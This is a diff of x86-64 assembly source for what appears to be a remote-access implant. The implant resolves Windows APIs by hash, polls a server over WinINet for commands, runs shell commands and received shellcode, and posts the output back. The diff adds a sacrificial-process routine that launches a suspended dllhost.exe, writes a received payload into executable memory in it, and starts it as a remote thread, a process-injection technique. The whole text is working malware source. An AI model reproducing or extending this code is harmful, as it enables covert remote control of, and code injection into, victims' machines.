@@ -1,7 +1,7 @@
 start:
     cld
     mov rbp, rsp
-    sub rsp, 8192
+    sub rsp, 16384
     and rsp, 0xFFFFFFFFFFFFFFF0
 
 resolve_kernel32:
@@ -78,6 +78,31 @@ search_kernel32:
     mov r8d, 0x749fd823
     call lookup_api
     mov [rbp - 208], rax
+
+    mov rcx, r12
+    mov r8d, 0x6e1a959c
+    call lookup_api
+    mov [rbp - 688], rax
+
+    mov rcx, r12
+    mov r8d, 0xd83d6aa1
+    call lookup_api
+    mov [rbp - 696], rax
+
+    mov rcx, r12
+    mov r8d, 0x72bd9cdd
+    call lookup_api
+    mov [rbp - 704], rax
+
+    mov rcx, r12
+    mov r8d, 0xb407c411
+    call lookup_api
+    mov [rbp - 712], rax
+
+    mov rcx, r12
+    mov r8d, 0x78b5b983
+    call lookup_api
+    mov [rbp - 720], rax
 
 load_wininet:
     mov rax, 0x2e74656e696e6977
@@ -265,8 +290,14 @@ read_command:
     cmp byte ptr [rbp - 2048], 0xFC
     je execute_shellcode
 
+    cmp byte ptr [rbp - 2048], 0xFB
+    je execute_assembly
+
     cmp byte ptr [rbp - 2048], 0xFD
     je execute_assembly
+
+    cmp byte ptr [rbp - 2048], 0xFE
+    je executor_exit_graceful
 
 execute_with_pipes:
     lea rdi, [rbp - 400]
@@ -331,7 +362,7 @@ copy_command:
     mov qword ptr [rsp + 56], rax
     lea rax, [rbp - 504]
     mov qword ptr [rsp + 64], rax
-    lea rax, [rbp - 528]
+    lea rax, [rbp - 608]
     mov qword ptr [rsp + 72], rax
 
     call [rbp - 40]
@@ -345,7 +376,7 @@ copy_command:
     call [rbp - 24]
     add rsp, 32
 
-    mov rcx, [rbp - 528]
+    mov rcx, [rbp - 608]
     mov edx, 5000
     sub rsp, 32
     call [rbp - 56]
@@ -354,10 +385,26 @@ copy_command:
     mov qword ptr [rbp - 152], 0
 
 read_output_loop:
-    lea rdx, [rbp - 6144]
+    mov qword ptr [rbp - 160], 0
+    mov rcx, [rbp - 136]
+    xor rdx, rdx
+    xor r8, r8
+    xor r9, r9
+    sub rsp, 56
+    lea rax, [rbp - 160]
+    mov qword ptr [rsp + 32], rax
+    mov qword ptr [rsp + 40], 0
+    call [rbp - 712]
+    add rsp, 56
+    test eax, eax
+    jz read_done
+    cmp dword ptr [rbp - 160], 0
+    je read_done
+
+    lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
-    mov r8, 2000
+    mov r8, 8000
     lea r9, [rbp - 160]
 
     sub rsp, 48
@@ -373,16 +420,16 @@ read_output_loop:
     jz read_done
 
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 4000
+    cmp qword ptr [rbp - 152], 8000
     jb read_output_loop
 
 read_done:
-    mov rcx, [rbp - 528]
+    mov rcx, [rbp - 608]
     sub rsp, 32
     call [rbp - 24]
     add rsp, 32
 
-    mov rcx, [rbp - 520]
+    mov rcx, [rbp - 600]
     sub rsp, 32
     call [rbp - 24]
     add rsp, 32
@@ -457,7 +504,7 @@ send_post_request:
     xor r9, r9
     jmp post_send
 post_body_ptr:
-    lea r9, [rbp - 6144]
+    lea r9, [rbp - 12192]
 post_send:
     sub rsp, 48
     mov qword ptr [rsp + 32], rax
@@ -468,6 +515,260 @@ close_post_request:
     mov rcx, [rbp - 168]
     sub rsp, 32
     call [rbp - 112]
+    add rsp, 32
+    jmp close_get_request
+
+remote_sacrificial_exec:
+    mov rax, [rbp - 152]
+    mov [rbp - 280], rax
+
+    lea rdi, [rbp - 400]
+    mov ecx, 24
+    xor eax, eax
+    rep stosb
+
+    mov dword ptr [rbp - 400], 24
+    mov dword ptr [rbp - 384], 1
+
+    lea rcx, [rbp - 136]
+    lea rdx, [rbp - 144]
+    lea r8, [rbp - 400]
+    xor r9, r9
+    sub rsp, 32
+    call [rbp - 32]
+    add rsp, 32
+    test eax, eax
+    jz remote_se_fail_cp
+
+    lea rdi, [rbp - 504]
+    mov ecx, 104
+    xor eax, eax
+    rep stosb
+
+    mov dword ptr [rbp - 504], 104
+    mov dword ptr [rbp - 444], 0x101
+    mov word ptr [rbp - 440], 0
+
+    mov rax, [rbp - 144]
+    mov [rbp - 416], rax
+    mov [rbp - 408], rax
+
+    mov rax, 0x6f646e69575c3a43
+    mov qword ptr [rbp - 4096], rax
+    mov rax, 0x65747379535c7377
+    mov qword ptr [rbp - 4088], rax
+    mov rax, 0x686c6c645c32336d
+    mov qword ptr [rbp - 4080], rax
+    mov rax, 0x006578652e74736f
+    mov qword ptr [rbp - 4072], rax
+    mov qword ptr [rbp - 4064], 0
+
+    lea rdi, [rbp - 608]
+    mov ecx, 24
+    xor eax, eax
+    rep stosb
+
+    xor rcx, rcx
+    lea rdx, [rbp - 4096]
+    xor r8, r8
+    xor r9, r9
+    sub rsp, 80
+    mov qword ptr [rsp + 32], 1
+    mov qword ptr [rsp + 40], 4
+    mov qword ptr [rsp + 48], 0
+    mov qword ptr [rsp + 56], 0
+    lea rax, [rbp - 504]
+    mov qword ptr [rsp + 64], rax
+    lea rax, [rbp - 608]
+    mov qword ptr [rsp + 72], rax
+    call [rbp - 40]
+    add rsp, 80
+    test eax, eax
+    jz remote_se_fail_cproc
+
+    mov rcx, [rbp - 144]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 608]
+    xor rdx, rdx
+    mov r8, [rbp - 280]
+    mov r9, 0x3000
+    sub rsp, 40
+    mov qword ptr [rsp + 32], 0x40
+    call [rbp - 688]
+    add rsp, 40
+    test rax, rax
+    jz remote_se_fail_after_cp
+
+    mov [rbp - 288], rax
+
+    mov rcx, [rbp - 608]
+    mov rdx, [rbp - 288]
+    mov r8, [rbp - 176]
+    mov r9, [rbp - 280]
+    sub rsp, 40
+    mov qword ptr [rsp + 32], 0
+    call [rbp - 696]
+    add rsp, 40
+    test eax, eax
+    jz remote_se_fail_after_cp
+
+    mov rcx, [rbp - 608]
+    xor rdx, rdx
+    xor r8, r8
+    mov r9, [rbp - 288]
+    sub rsp, 56
+    mov qword ptr [rsp + 32], 0
+    mov qword ptr [rsp + 40], 0
+    mov qword ptr [rsp + 48], 0
+    call [rbp - 704]
+    add rsp, 56
+    test rax, rax
+    jz remote_se_fail_after_cp
+
+    mov [rbp - 296], rax
+
+    mov rcx, [rbp - 296]
+    mov edx, 0x2bf20
+    sub rsp, 32
+    call [rbp - 56]
+    add rsp, 32
+
+    mov rcx, [rbp - 296]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov qword ptr [rbp - 152], 0
+
+remote_se_read_loop:
+    mov qword ptr [rbp - 160], 0
+    mov rcx, [rbp - 136]
+    xor rdx, rdx
+    xor r8, r8
+    xor r9, r9
+    sub rsp, 56
+    lea rax, [rbp - 160]
+    mov qword ptr [rsp + 32], rax
+    mov qword ptr [rsp + 40], 0
+    call [rbp - 712]
+    add rsp, 56
+    test eax, eax
+    jz remote_se_read_done
+    cmp dword ptr [rbp - 160], 0
+    je remote_se_read_done
+
+    lea rdx, [rbp - 12192]
+    add rdx, [rbp - 152]
+    mov rcx, [rbp - 136]
+    mov r8, 8000
+    lea r9, [rbp - 160]
+    sub rsp, 48
+    mov qword ptr [rsp + 32], 0
+    call [rbp - 48]
+    add rsp, 48
+    test eax, eax
+    jz remote_se_read_done
+    mov eax, [rbp - 160]
+    test eax, eax
+    jz remote_se_read_done
+    add [rbp - 152], rax
+    cmp qword ptr [rbp - 152], 8000
+    jb remote_se_read_loop
+
+remote_se_read_done:
+    mov rcx, [rbp - 608]
+    xor edx, edx
+    sub rsp, 32
+    call [rbp - 720]
+    add rsp, 32
+
+    mov rcx, [rbp - 608]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 600]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 136]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 176]
+    xor rdx, rdx
+    mov r8, 0x8000
+    sub rsp, 32
+    call [rbp - 192]
+    add rsp, 32
+
+    jmp open_post_request
+
+remote_se_fail_cp:
+    mov rcx, [rbp - 176]
+    xor rdx, rdx
+    mov r8, 0x8000
+    sub rsp, 32
+    call [rbp - 192]
+    add rsp, 32
+    jmp close_get_request
+
+remote_se_fail_cproc:
+    mov rcx, [rbp - 136]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 144]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 176]
+    xor rdx, rdx
+    mov r8, 0x8000
+    sub rsp, 32
+    call [rbp - 192]
+    add rsp, 32
+    jmp close_get_request
+
+remote_se_fail_after_cp:
+    mov rcx, [rbp - 608]
+    mov edx, 1
+    sub rsp, 32
+    call [rbp - 720]
+    add rsp, 32
+
+    mov rcx, [rbp - 608]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 600]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 136]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 144]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 176]
+    xor rdx, rdx
+    mov r8, 0x8000
+    sub rsp, 32
+    call [rbp - 192]
     add rsp, 32
     jmp close_get_request
 
@@ -502,8 +803,20 @@ execute_shellcode:
     jmp close_get_request
 
 execute_assembly:
+    cmp r12, 5
+    jb close_get_request
+    mov eax, dword ptr [rbp - 2047]
+    test eax, eax
+    jz close_get_request
+    cmp eax, 0x10000000
+    ja close_get_request
+    sub eax, 5
+    jb close_get_request
+    test eax, eax
+    jz close_get_request
+    mov r11d, eax
     xor rcx, rcx
-    mov rdx, 0x100000
+    mov edx, r11d
     mov r8, 0x3000
     mov r9, 0x40
     sub rsp, 32
@@ -514,14 +827,13 @@ execute_assembly:
 
     mov [rbp - 176], rax
 
-    mov rdi, [rbp - 176]
-    lea rsi, [rbp - 2047]
     mov rcx, r12
-    dec rcx
+    sub rcx, 5
+    mov rdi, [rbp - 176]
+    lea rsi, [rbp - 2043]
     rep movsb
-
     mov rax, r12
-    dec rax
+    sub rax, 5
     mov [rbp - 152], rax
 
 read_shellcode_chunks:
@@ -543,6 +855,19 @@ read_shellcode_chunks:
     jmp read_shellcode_chunks
 
 shellcode_recv_done:
+    mov rcx, [rbp - 120]
+    test rcx, rcx
+    jz asm_req_already_closed
+    sub rsp, 32
+    call [rbp - 112]
+    add rsp, 32
+asm_req_already_closed:
+    xor eax, eax
+    mov [rbp - 120], rax
+
+    cmp byte ptr [rbp - 2048], 0xFB
+    je remote_sacrificial_exec
+
     mov rcx, -11
     sub rsp, 32
     call [rbp - 200]
@@ -600,10 +925,26 @@ shellcode_recv_done:
     mov qword ptr [rbp - 152], 0
 
 read_assembly_output:
-    lea rdx, [rbp - 6144]
+    mov qword ptr [rbp - 160], 0
+    mov rcx, [rbp - 136]
+    xor rdx, rdx
+    xor r8, r8
+    xor r9, r9
+    sub rsp, 56
+    lea rax, [rbp - 160]
+    mov qword ptr [rsp + 32], rax
+    mov qword ptr [rsp + 40], 0
+    call [rbp - 712]
+    add rsp, 56
+    test eax, eax
+    jz assembly_read_done
+    cmp dword ptr [rbp - 160], 0
+    je assembly_read_done
+
+    lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
-    mov r8, 2000
+    mov r8, 8000
     lea r9, [rbp - 160]
     sub rsp, 48
     mov qword ptr [rsp + 32], 0
@@ -615,7 +956,7 @@ read_assembly_output:
     test eax, eax
     jz assembly_read_done
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 4000
+    cmp qword ptr [rbp - 152], 8000
     jb read_assembly_output
 
 assembly_read_done:
@@ -644,9 +985,13 @@ assembly_free_bail:
 
 close_get_request:
     mov rcx, [rbp - 120]
+    test rcx, rcx
+    jz close_connect
     sub rsp, 32
     call [rbp - 112]
     add rsp, 32
+    xor eax, eax
+    mov [rbp - 120], rax
 
 close_connect:
     mov rcx, r15
@@ -654,6 +999,12 @@ close_connect:
     call [rbp - 112]
     add rsp, 32
     jmp executor_loop
+
+executor_exit_graceful:
+    mov rcx, r14
+    sub rsp, 32
+    call [rbp - 112]
+    add rsp, 32
 
 executor_exit:
     ret
